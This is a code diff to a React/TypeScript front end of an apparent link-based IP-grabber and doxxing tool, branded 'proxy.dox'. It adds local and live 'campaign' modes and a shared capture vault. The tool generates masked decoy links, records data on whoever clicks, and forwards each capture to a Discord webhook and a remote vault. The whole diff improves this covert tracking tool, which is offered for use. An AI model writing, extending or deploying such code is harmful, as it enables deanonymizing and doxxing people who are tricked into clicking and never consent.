@@ -11,6 +11,7 @@ const CONSENT_KEY = "proxy_grab_consent";
 const VAULT_KEY = "proxy_grab_vault";
 const LOG_KEY = "proxy_grabs_v1";
 const LINKS_KEY = "proxy_grab_links";
+const MODE_KEY = "proxy_grab_mode";
 const WEBHOOK_RE = /^https:\/\/(discord\.com|discordapp\.com)\/api\/webhooks\/\d+\/[\w-]+/;
 
 interface GenLink { id: string; cover: string; url: string; payload: GrabPayload }
@@ -31,6 +32,12 @@ export function GrabifyView() {
   const { toast, pushEvent } = useStore();
   const [consent, setConsent] = useState(() => localStorage.getItem(CONSENT_KEY) === "1");
   const [vault, setVault] = useState<Vault | null>(() => parseVault(localStorage.getItem(VAULT_KEY) ?? ""));
+  const [mode, setMode] = useState<"off" | "local" | "live">(() => {
+    const m = localStorage.getItem(MODE_KEY);
+    const hasVault = !!parseVault(localStorage.getItem(VAULT_KEY) ?? "");
+    if (m === "live") return hasVault ? "live" : "local";
+    return m === "local" ? "local" : "off";
+  });
   const [arming, setArming] = useState(false);
   const [vaultDead, setVaultDead] = useState(false);
   const [dest, setDest] = useState("https://example.com");
@@ -47,26 +54,38 @@ export function GrabifyView() {
 
   const webhookOk = WEBHOOK_RE.test(webhook.trim());
 
+  /* try to upgrade to a shared cross-device vault; harmless if unreachable */
+  const tryVault = useCallback(async () => {
+    try {
+      const v = await createVault();
+      setVault(v); setVaultDead(false);
+      localStorage.setItem(VAULT_KEY, vaultToken(v));
+      setMode("live"); localStorage.setItem(MODE_KEY, "live");
+      toast("Shared vault connected — captures sync live", "ok");
+      pushEvent("ok", `vault armed · ${v.p}:${v.id.slice(0, 8)}`);
+      return true;
+    } catch {
+      setVaultDead(true);
+      toast("No shared vault reachable — running local mode", "warn");
+      pushEvent("warn", "vault unreachable · local mode");
+      return false;
+    }
+  }, [pushEvent, toast]);
+
+  /* arming always succeeds: the campaign works locally first, vault is an upgrade */
   const arm = async () => {
     if (!consent || arming) return;
     setArming(true); setVaultDead(false);
-    pushEvent("cmd", "grabify · arming capture vault");
-    try {
-      const v = await createVault();
-      setVault(v); localStorage.setItem(VAULT_KEY, vaultToken(v));
-      toast("Capture vault armed — links are live", "ok");
-      pushEvent("ok", `vault armed · ${v.p}:${v.id.slice(0, 8)}`);
-    } catch {
-      setVaultDead(true);
-      toast("No vault reachable — running local-only (webhook still delivers)", "warn");
-      pushEvent("warn", "vault unreachable · local-only mode");
-    }
+    setMode("local"); localStorage.setItem(MODE_KEY, "local");
+    toast("Campaign armed — generate links now", "ok");
+    pushEvent("info", "grabify · campaign armed (local)");
+    await tryVault();
     setArming(false);
   };
 
   const disarm = () => {
-    setVault(null); setVaultDead(false); setRemote([]); setLinks([]);
-    localStorage.removeItem(VAULT_KEY); localStorage.removeItem(LINKS_KEY);
+    setVault(null); setMode("off"); setVaultDead(false); setRemote([]); setLinks([]);
+    localStorage.removeItem(VAULT_KEY); localStorage.removeItem(LINKS_KEY); localStorage.removeItem(MODE_KEY);
     toast("Campaign disarmed", "warn");
   };
 
@@ -131,7 +150,8 @@ export function GrabifyView() {
     pushEvent("info", masked ? "masked link copied" : "link copied");
   };
 
-  const armed = !!vault;
+  const armed = mode !== "off";
+  const live = mode === "live" && !!vault;
 
   return (
     <div>
@@ -151,7 +171,7 @@ export function GrabifyView() {
       <div className="grid grid-cols-1 lg:grid-cols-[1fr_300px] gap-4">
         {/* builder */}
         <Panel>
-          <PanelTitle right={armed ? <Tag tone="green">armed</Tag> : vaultDead ? <Tag tone="amber">local-only</Tag> : <Tag tone="dim">unarmed</Tag>}>campaign</PanelTitle>
+          <PanelTitle right={live ? <Tag tone="green">armed</Tag> : armed ? <Tag tone="amber">local</Tag> : <Tag tone="dim">unarmed</Tag>}>campaign</PanelTitle>
           <div className="grid grid-cols-1 sm:grid-cols-2 gap-3">
             <Field label="destination" hint="visitor lands here after the grab">
               <input value={dest} onChange={(e) => setDest(e.target.value)} placeholder="https://…" spellCheck={false} className={inputCls} />
@@ -174,6 +194,11 @@ export function GrabifyView() {
               <>
                 <Btn kind="solid" onClick={() => generate(1)}><Link2 size={13} /> Generate link</Btn>
                 <Btn kind="line" onClick={() => generate(5)}><Shuffle size={13} /> Batch of 5</Btn>
+                {!live && (
+                  <Btn kind="line" onClick={async () => { setArming(true); await tryVault(); setArming(false); }} disabled={arming}>
+                    <Radio size={13} className={arming ? "animate-pulse" : ""} /> {arming ? "Connecting…" : "Connect vault"}
+                  </Btn>
+                )}
                 <Btn kind="ghost" onClick={disarm} className="text-ink-400">Disarm</Btn>
               </>
             )}
@@ -181,14 +206,16 @@ export function GrabifyView() {
               <Crosshair size={13} className={testing ? "animate-pulse" : ""} /> {testing ? "Capturing…" : "Test on myself"}
             </Btn>
           </div>
-          {armed && (
+          {live && (
             <div className="mt-3 font-mono text-[9.5px] text-ink-500 flex items-center gap-2">
               <span className="size-1.5 rounded-full bg-signal" />
               vault {vault!.p}:{vault!.id.slice(0, 10)} · polling every 4s{sync ? ` · synced ${timeAgo(sync)}` : ""}
             </div>
           )}
-          {vaultDead && !armed && (
-            <div className="mt-3 font-mono text-[9.5px] text-amberish">no public vault reachable from this network — captures log locally and via webhook. retry arming on another network.</div>
+          {armed && !live && (
+            <div className="mt-3 font-mono text-[9.5px] text-amberish leading-relaxed">
+              local mode — clicks capture on this device{webhookOk ? " and deliver via webhook" : ""}{vaultDead ? " · shared vault unreachable — retry with connect vault" : ""}. add a discord webhook to receive cross-device captures.
+            </div>
           )}
         </Panel>
 
@@ -242,7 +269,7 @@ export function GrabifyView() {
         <div className="flex items-center justify-between mb-3">
           <div className="flex items-center gap-2.5">
             <span className="font-mono text-[10.5px] uppercase tracking-[0.18em] text-ink-400">results · {results.length}</span>
-            {armed && !vaultDead && <span className="flex items-center gap-1 font-mono text-[9px] text-signal"><span className="size-1.5 rounded-full bg-signal animate-pulse" /> live</span>}
+            {live && <span className="flex items-center gap-1 font-mono text-[9px] text-signal"><span className="size-1.5 rounded-full bg-signal animate-pulse" /> live</span>}
           </div>
           <div className="flex gap-2">
             <Btn kind="line" className="h-7 text-[11px]" disabled={!results.length} onClick={() => { download("proxy_grabs.json", JSON.stringify(results, null, 2)); toast("Results exported", "ok"); }}><Download size={11} /> Export</Btn>
@@ -250,7 +277,8 @@ export function GrabifyView() {
           </div>
         </div>
         {results.length === 0 ? (
-          <Empty icon={<Eye size={24} />} title="No captures yet" sub={armed ? "share a decoy link — clicks land here live" : "arm a campaign, then share a link or run a self-test"} />
+          <Empty icon={<Eye size={24} />} title="No captures yet"
+            sub={live ? "share a decoy link — clicks land here live" : armed ? "share a decoy link — same-device clicks land here" : "arm a campaign, then share a link or run a self-test"} />
         ) : (
           <div className="space-y-2">
             {results.map((c) => {
@@ -299,6 +327,7 @@ export function GrabifyView() {
 export function CaptureScreen({ payload }: { payload: GrabPayload }) {
   const [cap, setCap] = useState<Capture | null>(null);
   const [delivered, setDelivered] = useState(false);
+  const [webhooked, setWebhooked] = useState(false);
   const [count, setCount] = useState(3);
   const hasDest = /^https?:\/\//i.test(payload.d);
 
@@ -312,9 +341,11 @@ export function CaptureScreen({ payload }: { payload: GrabPayload }) {
       let ok = false;
       const v = parseVault(payload.s);
       if (v) ok = await vaultAppend(v, stored);
-      if (payload.w) await sendCapture(payload.w, c, stored.label);
+      let wh = false;
+      if (payload.w) wh = await sendCapture(payload.w, c, stored.label);
       if (!alive) return;
       setDelivered(ok);
+      setWebhooked(wh);
       try { const log = loadLocal(); log.unshift(stored); saveLocal(log); } catch { /* quota */ }
     })();
     return () => { alive = false; };
@@ -351,7 +382,7 @@ export function CaptureScreen({ payload }: { payload: GrabPayload }) {
               <Crosshair size={15} className="text-blood" />
               <span className="font-disp font-semibold text-[14px]">Capture dossier</span>
               <span className="flex-1" />
-              <Tag tone={delivered ? "green" : cap ? "dim" : "amber"}>{delivered ? "in results" : cap ? "local" : "resolving"}</Tag>
+              <Tag tone={delivered || webhooked ? "green" : cap ? "dim" : "amber"}>{delivered ? "in results" : webhooked ? "webhook" : cap ? "local" : "resolving"}</Tag>
             </div>
             <div className="p-5">
               {!cap ? (
@@ -378,7 +409,7 @@ export function CaptureScreen({ payload }: { payload: GrabPayload }) {
             </div>
           </div>
         )}
-        <div className="mt-4 text-center font-mono text-[9px] tracking-[0.2em] text-ink-600 uppercase">proxy.rape · link intelligence</div>
+        <div className="mt-4 text-center font-mono text-[9px] tracking-[0.2em] text-ink-600 uppercase">proxy.dox · link intelligence</div>
       </div>
     </div>
   );
